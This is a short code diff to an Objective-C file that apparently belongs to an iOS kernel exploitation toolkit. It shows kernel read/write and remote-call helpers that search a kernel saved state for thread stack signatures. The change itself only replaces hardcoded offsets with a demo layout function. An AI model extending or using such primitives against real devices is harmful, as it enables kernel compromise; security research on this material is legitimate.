@@ -1,7 +1,6 @@
 #import "duo_worker_io.h"
 #import "demo_target.h"
 #import "krw_private.h"
-#import "layout.h"
 
 #import <limits.h>
 #import <mach/arm/thread_status.h>
@@ -216,7 +215,7 @@ static BOOL RCIOWorkerRead64(uint64_t address, uint64_t* value) {
 }
 
 static BOOL RCIOWorkerFindTROStackSignature(uint64_t savedState, uint64_t kernelSP, uint64_t dummyTro, uint64_t masks, uint64_t* troSlot, uint64_t* maskSlot) {
-    const KRWDuoRemoteCallOffsets* o = &kKRWDuoRemoteCallOffsetsCurrent;
+    const RCDemoLayout* o = RCDemoCurrentLayout();
     if (RCArmKernelSavedStateSPOffset < 0x10) return NO;
     uint64_t rawFP = 0;
     if (!RCIOWorkerRead64(savedState + RCArmKernelSavedStateSPOffset - 0x10, &rawFP)) return NO;
@@ -293,7 +292,7 @@ static int RCIOWorkerCompleteWord(uint64_t address, uint64_t value) {
 static void* RCIOWorkerTROScript(void* rawState) {
     RCIOState* state = rawState;
     RCDuoTROPlan plan = state->plan;
-    const KRWDuoRemoteCallOffsets* o = &kKRWDuoRemoteCallOffsetsCurrent;
+    const RCDemoLayout* o = RCDemoCurrentLayout();
     BOOL hasPostWake = plan.postWake.triggerAddress != 0;
     BOOL postWakeValid = YES;
     if (hasPostWake) {
